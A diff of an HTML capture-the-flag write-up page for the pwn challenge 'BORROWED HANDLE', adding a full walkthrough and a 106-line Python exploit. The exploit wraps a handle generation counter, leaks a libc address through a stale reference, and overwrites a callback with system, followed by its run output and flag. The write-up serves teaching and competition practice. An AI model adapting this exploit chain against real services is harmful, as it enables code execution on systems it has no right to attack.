@@ -75,17 +75,209 @@ Flag format: 0xV01D{...}</p>
 
       <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
 
-      
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route route-h" style="--n:3">
+          <li><a class="stop" href="#first-attempt" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">First attempt</span></a></li>
+          <li><a class="stop" href="#the-chain" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">The chain</span></a></li>
+          <li><a class="stop" href="#solvepy" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">solve.py</span></a></li>
+        </ol>
+      </section>
 
       <div class="prose" id="wuBody" data-spoil="solution">
-<p>so there is 8 slot table and the handle is ((slot+1)&lt;&lt;16)|gen. parcels are in slot 1,3,5,7 and the freed ref stay in the table.</p>
-<p>i park 3,5,7 so slot 1 always get reused, then free a 1023 byte parcel 64 times, 1024 per free so the gen wrap to 0 and the old ref h=0x20000 work again. read on it leak the new parcel header (cb and magic), edit set cb=system, flush run it on cat flag.</p>
-<p>first run the client just hang and then die with TimeoutError. because it look for a line exactly OK. flag got no newline so it come out as &lt;flag&gt;OK.</p>
-<p><code>0xV01D{…}</code></p>
-<h2 id="screenshots"><a class="wu-anchor" href="#screenshots" aria-hidden="true">#</a>Screenshots</h2>
+<p>A native service keeps strings and parcels in an 8-slot object table and hands
+out references. A handle is <code>((slot + 1) &lt;&lt; 16) | generation</code>, and every acquire
+reply shows the raw handle. Objects can be closed, but their references stay in
+the table forever. <code>src/</code> has the service (<code>service.c</code>, <code>art_sim.c</code>) and the
+stdio harness the instance runs (<code>harness_stdio.c</code>); <code>libc.so.6</code> is the exact
+libc the service is linked against.</p>
 <p><img src="../images/writeups/0xv01d-final-exploit-2026-borrowed-handle-1.webp" alt="BORROWED HANDLE, handout" width="1600" height="948" loading="lazy"></p>
+<p>Two design decisions do the work. <code>release()</code> advances the slot generation by
+the released object&#39;s own length plus one:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">c</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-c"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-type">uint32_t</span> incr = obj_len(type, g_slots[s].ptr) + <span class="hljs-number">1</span>;</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">g_slots[s].gen = (<span class="hljs-type">uint16_t</span>)((g_slots[s].gen + incr) &amp; GEN_MASK);</span></span></code></pre>
+      
+    </figure><p>and <code>READ</code> on a reference whose slot has been recycled to a new object (the
+serial differs) dumps the first 16 bytes of whatever occupies the slot now.</p>
+<p>The free slots are split into two FIFO queues: strings draw from the even slots
+(0, 2, 4, 6) and parcels from the odd slots (1, 3, 5, 7). A stale string
+reference can never resolve to a parcel, so the stale reference has to be a
+parcel reference.</p>
+<h2 id="first-attempt"><a class="wu-anchor" href="#first-attempt" aria-hidden="true">#</a>First attempt</h2>
+<p>The chain itself worked on the first live run, but the client hung at the end.
+It waited for a reply line that was exactly <code>OK</code>:</p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">line = f.readline().decode(<span class="hljs-string">&quot;latin1&quot;</span>).rstrip(<span class="hljs-string">&quot;\r\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">if</span> line == <span class="hljs-string">&quot;OK&quot;</span>:</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-keyword">break</span></span></span></code></pre>
+      
+    </figure><p>The flag file has no trailing newline, so the harness writes <code>&lt;flag&gt;OK</code> on one
+line and that check never fires. The socket times out:</p>
 <p><img src="../images/writeups/0xv01d-final-exploit-2026-borrowed-handle-2.webp" alt="BORROWED HANDLE, stuck" width="1600" height="948" loading="lazy"></p>
-<p><img src="../images/writeups/0xv01d-final-exploit-2026-borrowed-handle-3.webp" alt="BORROWED HANDLE, solve" width="1600" height="948" loading="lazy"></p>
+<p>The fix is to strip a trailing <code>OK</code> from the line instead of matching the whole
+line.</p>
+<h2 id="the-chain"><a class="wu-anchor" href="#the-chain" aria-hidden="true">#</a>The chain</h2>
+<ol>
+<li><strong>Park the other parcel slots.</strong> Parcels come from slots 1, 3, 5, 7 in FIFO
+order. Creating three parcels after the first one leaves slots 3, 5 and 7
+live, so every later <code>PARCEL</code> reuses slot 1.</li>
+<li><strong>Wrap slot 1&#39;s generation.</strong> A parcel with a 1023-byte payload advances the
+generation by 1024 when released. 64 releases give <code>64 * 1024 = 65536</code>, which
+is 0 modulo 2^16, so slot 1&#39;s generation comes back to 0 and the first parcel
+reference (handle <code>0x20000</code>, gen 0) resolves again.</li>
+<li><strong>Leak the header.</strong> The slot now holds a fresh parcel with a different
+serial, so <code>READ</code> on the stale reference takes the stale-alias branch and
+dumps the new parcel header: <code>cb</code> (a <code>puts</code> pointer) and the magic
+<code>0x4445574f52524f42</code> (&quot;BORROWED&quot;).</li>
+<li><strong>Overwrite the callback.</strong> <code>EDIT</code> on the stale reference writes 16 bytes at
+the parcel header: <code>cb = system</code>, magic preserved.</li>
+<li><strong>Flush.</strong> <code>FLUSH</code> on the live parcel reference checks the magic and calls
+<code>cb(cmd)</code>, where <code>cmd</code> is the harness&#39;s <code>cat &lt;flag path&gt;</code>.</li>
+</ol>
+<h2 id="solvepy"><a class="wu-anchor" href="#solvepy" aria-hidden="true">#</a>solve.py</h2>
+<figure class="wu-code is-collapsible" data-lines="106">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">#!/usr/bin/env python3</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;BORROWED HANDLE (0xV01D CTF 2026, pwn).</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-string">The service keeps 8 object slots. A handle is ((slot + 1) &lt;&lt; 16) | gen and</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-string">release() advances the slot generation by the released object&#x27;s length + 1.</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-string">Parcels live in the odd slots (1, 3, 5, 7) and are handed out FIFO.</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-string"></span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-string">  * Hold slots 3, 5, 7 live so every later PARCEL reuses slot 1.</span></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-string">  * A parcel with a 1023-byte payload advances slot 1&#x27;s generation by 1024.</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-string">    64 releases give 65536 == 0 mod 2^16, so slot 1&#x27;s generation wraps back</span></span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"><span class="hljs-string">    to 0 and the first parcel reference (handle 0x20000) resolves again.</span></span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc"><span class="hljs-string">  * The slot now holds a different parcel (new serial), so READ on that</span></span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"><span class="hljs-string">    stale reference dumps the first 16 bytes of the new parcel header:</span></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-string">    cb = puts and magic = &quot;BORROWED&quot;.</span></span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc"><span class="hljs-string">  * EDIT on the stale reference writes 16 bytes at the parcel header:</span></span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc"><span class="hljs-string">    cb = system, magic kept intact.</span></span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc"><span class="hljs-string">  * FLUSH on the live parcel reference calls cb(cmd) = system(&quot;cat &lt;flag&gt;&quot;).</span></span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc"><span class="hljs-string">&quot;&quot;&quot;</span></span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc"><span class="hljs-keyword">import</span> re</span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc"><span class="hljs-keyword">import</span> socket</span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc"><span class="hljs-keyword">import</span> sys</span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc">MAGIC = <span class="hljs-number">0x4445574F52524F42</span>          <span class="hljs-comment"># &quot;BORROWED&quot; little-endian</span></span></span>
+<span class="wu-line" data-line="24"><span class="wu-ln">24</span><span class="wu-lc">PUTS_OFF = <span class="hljs-number">0x87A00</span>                  <span class="hljs-comment"># shipped libc.so.6 (glibc 2.39)</span></span></span>
+<span class="wu-line" data-line="25"><span class="wu-ln">25</span><span class="wu-lc">SYSTEM_OFF = <span class="hljs-number">0x58780</span></span></span>
+<span class="wu-line" data-line="26"><span class="wu-ln">26</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="27"><span class="wu-ln">27</span><span class="wu-lc">HOST = <span class="hljs-string">&quot;borrowed.txtt.xyz&quot;</span></span></span>
+<span class="wu-line" data-line="28"><span class="wu-ln">28</span><span class="wu-lc">PORT = <span class="hljs-number">11383</span></span></span>
+<span class="wu-line" data-line="29"><span class="wu-ln">29</span><span class="wu-lc">PAYLOAD_LEN = <span class="hljs-number">1023</span>                  <span class="hljs-comment"># len + 1 = 1024 per release</span></span></span>
+<span class="wu-line" data-line="30"><span class="wu-ln">30</span><span class="wu-lc">RELEASES = <span class="hljs-number">65536</span> // (PAYLOAD_LEN + <span class="hljs-number">1</span>)</span></span>
+<span class="wu-line" data-line="31"><span class="wu-ln">31</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="32"><span class="wu-ln">32</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">main</span>():</span></span>
+<span class="wu-line" data-line="33"><span class="wu-ln">33</span><span class="wu-lc">    host = sys.argv[<span class="hljs-number">1</span>] <span class="hljs-keyword">if</span> <span class="hljs-built_in">len</span>(sys.argv) &gt; <span class="hljs-number">1</span> <span class="hljs-keyword">else</span> HOST</span></span>
+<span class="wu-line" data-line="34"><span class="wu-ln">34</span><span class="wu-lc">    port = <span class="hljs-built_in">int</span>(sys.argv[<span class="hljs-number">2</span>]) <span class="hljs-keyword">if</span> <span class="hljs-built_in">len</span>(sys.argv) &gt; <span class="hljs-number">2</span> <span class="hljs-keyword">else</span> PORT</span></span>
+<span class="wu-line" data-line="35"><span class="wu-ln">35</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="36"><span class="wu-ln">36</span><span class="wu-lc">    s = socket.create_connection((host, port), timeout=<span class="hljs-number">30</span>)</span></span>
+<span class="wu-line" data-line="37"><span class="wu-ln">37</span><span class="wu-lc">    s.settimeout(<span class="hljs-number">30</span>)</span></span>
+<span class="wu-line" data-line="38"><span class="wu-ln">38</span><span class="wu-lc">    f = s.makefile(<span class="hljs-string">&quot;rb&quot;</span>)</span></span>
+<span class="wu-line" data-line="39"><span class="wu-ln">39</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="40"><span class="wu-ln">40</span><span class="wu-lc">    <span class="hljs-keyword">def</span> <span class="hljs-title function_">cmd</span>(<span class="hljs-params">line</span>):</span></span>
+<span class="wu-line" data-line="41"><span class="wu-ln">41</span><span class="wu-lc">        s.sendall(line.encode() + <span class="hljs-string">b&quot;\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="42"><span class="wu-ln">42</span><span class="wu-lc">        <span class="hljs-keyword">return</span> f.readline().decode(<span class="hljs-string">&quot;latin1&quot;</span>).rstrip(<span class="hljs-string">&quot;\r\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="43"><span class="wu-ln">43</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="44"><span class="wu-ln">44</span><span class="wu-lc">    <span class="hljs-keyword">while</span> <span class="hljs-literal">True</span>:                                  <span class="hljs-comment"># banner up to READY</span></span></span>
+<span class="wu-line" data-line="45"><span class="wu-ln">45</span><span class="wu-lc">        line = f.readline().decode(<span class="hljs-string">&quot;latin1&quot;</span>).rstrip(<span class="hljs-string">&quot;\r\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="46"><span class="wu-ln">46</span><span class="wu-lc">        <span class="hljs-keyword">if</span> line == <span class="hljs-string">&quot;READY&quot;</span>:</span></span>
+<span class="wu-line" data-line="47"><span class="wu-ln">47</span><span class="wu-lc">            <span class="hljs-keyword">break</span></span></span>
+<span class="wu-line" data-line="48"><span class="wu-ln">48</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="49"><span class="wu-ln">49</span><span class="wu-lc">    payload = <span class="hljs-string">&quot;41&quot;</span> * PAYLOAD_LEN</span></span>
+<span class="wu-line" data-line="50"><span class="wu-ln">50</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="51"><span class="wu-ln">51</span><span class="wu-lc">    <span class="hljs-comment"># r0: first parcel -&gt; slot 1, gen 0. Keep it as the stale reference.</span></span></span>
+<span class="wu-line" data-line="52"><span class="wu-ln">52</span><span class="wu-lc">    rep = cmd(<span class="hljs-string">&quot;PARCEL &quot;</span> + payload)</span></span>
+<span class="wu-line" data-line="53"><span class="wu-ln">53</span><span class="wu-lc">    ref0 = <span class="hljs-built_in">int</span>(re.<span class="hljs-keyword">match</span>(<span class="hljs-string">r&quot;OK r=(\d+) h=0x20000&quot;</span>, rep).group(<span class="hljs-number">1</span>))</span></span>
+<span class="wu-line" data-line="54"><span class="wu-ln">54</span><span class="wu-lc">    <span class="hljs-keyword">assert</span> cmd(<span class="hljs-string">&quot;REL %d&quot;</span> % ref0) == <span class="hljs-string">&quot;OK&quot;</span>          <span class="hljs-comment"># release #1 of slot 1</span></span></span>
+<span class="wu-line" data-line="55"><span class="wu-ln">55</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="56"><span class="wu-ln">56</span><span class="wu-lc">    <span class="hljs-comment"># park slots 3, 5, 7 so the parcel queue only ever hands back slot 1</span></span></span>
+<span class="wu-line" data-line="57"><span class="wu-ln">57</span><span class="wu-lc">    <span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">3</span>):</span></span>
+<span class="wu-line" data-line="58"><span class="wu-ln">58</span><span class="wu-lc">        <span class="hljs-keyword">assert</span> cmd(<span class="hljs-string">&quot;PARCEL &quot;</span> + payload).startswith(<span class="hljs-string">&quot;OK r=&quot;</span>)</span></span>
+<span class="wu-line" data-line="59"><span class="wu-ln">59</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="60"><span class="wu-ln">60</span><span class="wu-lc">    <span class="hljs-comment"># remaining releases; the generation comes back to 0 mod 2^16</span></span></span>
+<span class="wu-line" data-line="61"><span class="wu-ln">61</span><span class="wu-lc">    <span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(RELEASES - <span class="hljs-number">1</span>):</span></span>
+<span class="wu-line" data-line="62"><span class="wu-ln">62</span><span class="wu-lc">        rep = cmd(<span class="hljs-string">&quot;PARCEL &quot;</span> + payload)</span></span>
+<span class="wu-line" data-line="63"><span class="wu-ln">63</span><span class="wu-lc">        r = <span class="hljs-built_in">int</span>(re.<span class="hljs-keyword">match</span>(<span class="hljs-string">r&quot;OK r=(\d+) h=0x2[0-9a-f]{4}&quot;</span>, rep).group(<span class="hljs-number">1</span>))</span></span>
+<span class="wu-line" data-line="64"><span class="wu-ln">64</span><span class="wu-lc">        <span class="hljs-keyword">assert</span> cmd(<span class="hljs-string">&quot;REL %d&quot;</span> % r) == <span class="hljs-string">&quot;OK&quot;</span></span></span>
+<span class="wu-line" data-line="65"><span class="wu-ln">65</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="66"><span class="wu-ln">66</span><span class="wu-lc">    <span class="hljs-comment"># occupy slot 1 with a fresh parcel: gen 0 again, new serial</span></span></span>
+<span class="wu-line" data-line="67"><span class="wu-ln">67</span><span class="wu-lc">    rep = cmd(<span class="hljs-string">&quot;PARCEL &quot;</span> + payload)</span></span>
+<span class="wu-line" data-line="68"><span class="wu-ln">68</span><span class="wu-lc">    <span class="hljs-keyword">assert</span> rep.endswith(<span class="hljs-string">&quot;h=0x20000&quot;</span>), rep</span></span>
+<span class="wu-line" data-line="69"><span class="wu-ln">69</span><span class="wu-lc">    live = <span class="hljs-built_in">int</span>(re.<span class="hljs-keyword">match</span>(<span class="hljs-string">r&quot;OK r=(\d+)&quot;</span>, rep).group(<span class="hljs-number">1</span>))</span></span>
+<span class="wu-line" data-line="70"><span class="wu-ln">70</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="71"><span class="wu-ln">71</span><span class="wu-lc">    <span class="hljs-comment"># stale READ: first 16 bytes of the new parcel header</span></span></span>
+<span class="wu-line" data-line="72"><span class="wu-ln">72</span><span class="wu-lc">    leak = cmd(<span class="hljs-string">&quot;READ %d&quot;</span> % ref0)</span></span>
+<span class="wu-line" data-line="73"><span class="wu-ln">73</span><span class="wu-lc">    raw = <span class="hljs-built_in">bytes</span>.fromhex(leak.split()[<span class="hljs-number">1</span>])</span></span>
+<span class="wu-line" data-line="74"><span class="wu-ln">74</span><span class="wu-lc">    cb = <span class="hljs-built_in">int</span>.from_bytes(raw[:<span class="hljs-number">8</span>], <span class="hljs-string">&quot;little&quot;</span>)</span></span>
+<span class="wu-line" data-line="75"><span class="wu-ln">75</span><span class="wu-lc">    magic = <span class="hljs-built_in">int</span>.from_bytes(raw[<span class="hljs-number">8</span>:], <span class="hljs-string">&quot;little&quot;</span>)</span></span>
+<span class="wu-line" data-line="76"><span class="wu-ln">76</span><span class="wu-lc">    <span class="hljs-keyword">assert</span> magic == MAGIC, <span class="hljs-built_in">hex</span>(magic)</span></span>
+<span class="wu-line" data-line="77"><span class="wu-ln">77</span><span class="wu-lc">    libc = cb - PUTS_OFF</span></span>
+<span class="wu-line" data-line="78"><span class="wu-ln">78</span><span class="wu-lc">    system = libc + SYSTEM_OFF</span></span>
+<span class="wu-line" data-line="79"><span class="wu-ln">79</span><span class="wu-lc">    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;puts leak  = %#x&quot;</span> % cb)</span></span>
+<span class="wu-line" data-line="80"><span class="wu-ln">80</span><span class="wu-lc">    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;libc base  = %#x&quot;</span> % libc)</span></span>
+<span class="wu-line" data-line="81"><span class="wu-ln">81</span><span class="wu-lc">    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;system     = %#x&quot;</span> % system)</span></span>
+<span class="wu-line" data-line="82"><span class="wu-ln">82</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="83"><span class="wu-ln">83</span><span class="wu-lc">    <span class="hljs-comment"># overwrite cb, keep magic</span></span></span>
+<span class="wu-line" data-line="84"><span class="wu-ln">84</span><span class="wu-lc">    edit = cmd(<span class="hljs-string">&quot;EDIT %d 16 %s&quot;</span> % (</span></span>
+<span class="wu-line" data-line="85"><span class="wu-ln">85</span><span class="wu-lc">        ref0,</span></span>
+<span class="wu-line" data-line="86"><span class="wu-ln">86</span><span class="wu-lc">        (system.to_bytes(<span class="hljs-number">8</span>, <span class="hljs-string">&quot;little&quot;</span>) + MAGIC.to_bytes(<span class="hljs-number">8</span>, <span class="hljs-string">&quot;little&quot;</span>)).<span class="hljs-built_in">hex</span>(),</span></span>
+<span class="wu-line" data-line="87"><span class="wu-ln">87</span><span class="wu-lc">    ))</span></span>
+<span class="wu-line" data-line="88"><span class="wu-ln">88</span><span class="wu-lc">    <span class="hljs-keyword">assert</span> edit == <span class="hljs-string">&quot;OK&quot;</span>, edit</span></span>
+<span class="wu-line" data-line="89"><span class="wu-ln">89</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="90"><span class="wu-ln">90</span><span class="wu-lc">    <span class="hljs-comment"># FLUSH on the live parcel ref -&gt; system(&quot;cat &lt;flag&gt;&quot;)</span></span></span>
+<span class="wu-line" data-line="91"><span class="wu-ln">91</span><span class="wu-lc">    s.sendall((<span class="hljs-string">&quot;FLUSH %d&quot;</span> % live).encode() + <span class="hljs-string">b&quot;\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="92"><span class="wu-ln">92</span><span class="wu-lc">    out = []</span></span>
+<span class="wu-line" data-line="93"><span class="wu-ln">93</span><span class="wu-lc">    <span class="hljs-keyword">while</span> <span class="hljs-literal">True</span>:</span></span>
+<span class="wu-line" data-line="94"><span class="wu-ln">94</span><span class="wu-lc">        line = f.readline().decode(<span class="hljs-string">&quot;latin1&quot;</span>).rstrip(<span class="hljs-string">&quot;\r\n&quot;</span>)</span></span>
+<span class="wu-line" data-line="95"><span class="wu-ln">95</span><span class="wu-lc">        <span class="hljs-keyword">if</span> <span class="hljs-keyword">not</span> line:</span></span>
+<span class="wu-line" data-line="96"><span class="wu-ln">96</span><span class="wu-lc">            <span class="hljs-keyword">break</span></span></span>
+<span class="wu-line" data-line="97"><span class="wu-ln">97</span><span class="wu-lc">        <span class="hljs-keyword">if</span> line.endswith(<span class="hljs-string">&quot;OK&quot;</span>):                  <span class="hljs-comment"># flag file has no newline</span></span></span>
+<span class="wu-line" data-line="98"><span class="wu-ln">98</span><span class="wu-lc">            line = line[:-<span class="hljs-number">2</span>]</span></span>
+<span class="wu-line" data-line="99"><span class="wu-ln">99</span><span class="wu-lc">            <span class="hljs-keyword">if</span> line:</span></span>
+<span class="wu-line" data-line="100"><span class="wu-ln">100</span><span class="wu-lc">                out.append(line)</span></span>
+<span class="wu-line" data-line="101"><span class="wu-ln">101</span><span class="wu-lc">            <span class="hljs-keyword">break</span></span></span>
+<span class="wu-line" data-line="102"><span class="wu-ln">102</span><span class="wu-lc">        out.append(line)</span></span>
+<span class="wu-line" data-line="103"><span class="wu-ln">103</span><span class="wu-lc">    <span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;\n&quot;</span>.join(out))</span></span>
+<span class="wu-line" data-line="104"><span class="wu-ln">104</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="105"><span class="wu-ln">105</span><span class="wu-lc"><span class="hljs-keyword">if</span> __name__ == <span class="hljs-string">&quot;__main__&quot;</span>:</span></span>
+<span class="wu-line" data-line="106"><span class="wu-ln">106</span><span class="wu-lc">    main()</span></span></code></pre>
+      <button type="button" class="wu-code-more" aria-expanded="false" data-more="+94 lines" data-less="show less">+94 lines</button>
+    </figure><p>Run it against the instance:</p>
+<figure class="wu-code wu-code-output" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-text">$ python3 solve.py
+puts leak  = 0x7660b9ebfa00
+libc base  = 0x7660b9e38000
+system     = 0x7660b9e90780
+0xV01D{half_mantle_fades_mossy_gulf_saves_mews}</code></pre>
+      
+    </figure><p><img src="../images/writeups/0xv01d-final-exploit-2026-borrowed-handle-3.webp" alt="BORROWED HANDLE, solve" width="1600" height="948" loading="lazy"></p>
+<p>The instance regenerates the recovered key on every start. The key I submitted
+and the platform accepted came from the first instance:
+<code>0xV01D{…}</code> (in <code>flag.txt</code>). The run
+above is a re-run on a fresh instance, which returned a new key; the chain is
+the same.</p>
 <p><img src="../images/writeups/0xv01d-final-exploit-2026-borrowed-handle-4.webp" alt="BORROWED HANDLE, flag" width="1600" height="948" loading="lazy"></p>
 
       </div>
@@ -131,7 +323,9 @@ Flag format: 0xV01D{...}</p>
         <h2 id="toc-h">On this page</h2>
         <ul class="toc">
             <li><a href="#tldr">TL;DR</a></li>
-            <li><a href="#screenshots">Screenshots</a></li>
+            <li><a href="#first-attempt">First attempt</a></li>
+            <li><a href="#the-chain">The chain</a></li>
+            <li><a href="#solvepy">solve.py</a></li>
             <li><a href="#flag-sec">Flag</a></li>
           </ul>
       </nav>
